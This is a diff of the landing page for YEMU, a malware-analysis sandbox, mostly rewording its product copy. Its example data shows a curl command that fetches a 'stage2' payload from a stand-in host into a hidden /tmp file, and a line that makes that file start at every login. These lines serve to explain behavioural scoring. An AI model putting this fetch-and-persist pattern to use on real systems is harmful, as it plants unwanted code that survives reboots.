@@ -19,33 +19,33 @@ const run = [
   {
     code: 'curl -s -m 5 http://update.example-cdn.net/stage2 -o /tmp/.stage2',
     seen: [
-      ['It used curl to download something.', 5],
-      ['It connected to a public address. YEMU’s fake internet answered, so nothing left the VM.', 15],
+      ['It downloaded something with curl.', 5],
+      ['It connected to an address on the internet. YEMU’s fake internet answered, so nothing left the VM.', 15],
     ],
   },
   {
     code: "printf '…Exec=/tmp/.stage2' > ~/.config/autostart/updater.desktop",
-    seen: [['It set a program to start every time you log in.', 20]],
+    seen: [['It made a program start every time you log in.', 20]],
   },
   {
     code: 'Both of those',
     plain: true,
-    seen: [['Normal programs rarely download a file and then do that.', 45]],
+    seen: [['Normal programs almost never download a file and then make it start by itself.', 45]],
   },
   {
-    code: 'The script itself',
+    code: 'The file itself',
     plain: true,
-    seen: [['It matched one of YEMU’s weaker rules.', 1]],
+    seen: [['It matched a YARA rule, but one we don’t trust much.', 1]],
   },
 ] as { code: string; plain?: boolean; seen: [string, number][] }[];
 const total = run.flatMap(({ seen }) => seen).reduce((sum, [, points]) => sum + points, 0);
 
 const records = [
-  ['Programs', 'What it started and which files it touched. On Windows, the registry too.'],
-  ['Network', 'Every site it tried to reach. A fake internet answers, so the file thinks it’s online.'],
-  ['Files', 'What it created, changed or deleted. You get a copy of any program it left behind.'],
-  ['Memory', 'Code hiding in the VM’s memory, found with Volatility and YARA.'],
-  ['Screen', 'A screenshot every 5 seconds.'],
+  ['Programs', 'The programs it started and the files it touched, plus the registry on Windows.'],
+  ['Network', 'Every site it tried to reach. A fake internet answers, so the file thinks it’s online and you see what it asks for.'],
+  ['Files', 'What it created, changed or deleted. If it left a program behind, you get a copy.'],
+  ['Memory', 'Code that only exists in memory. YEMU looks for it with Volatility and YARA.'],
+  ['Screen', 'A screenshot every 5 seconds, in case it shows a ransom note or an error message.'],
 ];
 ---
 
@@ -57,7 +57,7 @@ const records = [
     <div class="wrap">
       <div class="pitch">
         <h1>See what a suspicious file does.</h1>
-        <p>YEMU runs it in a virtual machine on your PC, watches what happens and gives it a score.</p>
+        <p>YEMU opens it in a virtual machine on your PC, writes down what it does and tells you how bad it looks.</p>
         <p class="actions">
           <a class="button" href="/download/">Download{release && ` YEMU ${release.version}`}</a>
           <span>Free and open source. Windows and Linux.</span>
@@ -90,8 +90,8 @@ const records = [
     <div class="wrap">
       <h2>Why it got {total}</h2>
       <p class="text">
-        <a href={SAMPLE_URL}>dropper.sh</a> is a harmless script we use for testing. It copies what real malware does:
-        download a file, then make it start on its own.
+        <a href={SAMPLE_URL}>dropper.sh</a> is a harmless script we use for testing. It does what a lot of real malware does: it
+        downloads a file and makes it start by itself.
       </p>
       <table class="run">
         <thead>
@@ -122,7 +122,7 @@ const records = [
         </tfoot>
       </table>
       <p class="text">
-        You get this list in every report. If you don’t agree with the points, you can change them.
+        Every report has this list. If you think something should count for more or less, you can change the points.
         <a href="/docs/scoring/">How scoring works</a>
       </p>
     </div>
@@ -133,12 +133,13 @@ const records = [
       <h2>This runs real malware</h2>
       <div class="columns">
         <p>
-          Every run starts from a clean copy of the VM. Before the file starts, YEMU checks that the VM can’t reach your
-          network. Your files are never uploaded.
+          The VM is reset before every run. YEMU also checks that it can’t reach your network, and won’t start the file if
+          it can. Your files are never uploaded.
         </p>
         <p>
-          It’s still risky. Malware can escape a VM, and some of it does nothing when it notices one. Use a PC you can
-          afford to lose, and read about <a href="/security/#threat-model">the risks</a> first.
+          It’s still risky, because malware can escape from a VM. Use a PC you can afford to lose, and read about
+          <a href="/security/#threat-model">the risks</a> first. Some malware also does nothing when it notices a VM, so a
+          clean result doesn’t prove a file is safe.
         </p>
       </div>
     </div>
@@ -160,7 +161,7 @@ const records = [
         </tbody>
       </table>
       <p class="text">
-        It works with Linux and Windows 11 VMs. <a href="/docs/what-a-run-records/">Everything in a report</a>
+        The VM can be Linux or Windows 11. <a href="/docs/what-a-run-records/">Everything in a report</a>
       </p>
     </div>
   </section>
@@ -170,8 +171,8 @@ const records = [
       <div>
         <h2>Set it up</h2>
         <p class="text">
-          You need QEMU, and virtualization turned on in your PC’s BIOS. <code>yemu doctor</code> tells you if
-          something’s missing. <code>yemu vm create</code> makes the VM for you.
+          You need QEMU, and virtualization turned on in your PC’s BIOS. Run <code>yemu doctor</code> to see if
+          anything’s missing, then <code>yemu vm create</code> to build the VM.
         </p>
         <p class="text"><a href="/docs/install/">Install guide</a></p>
       </div>
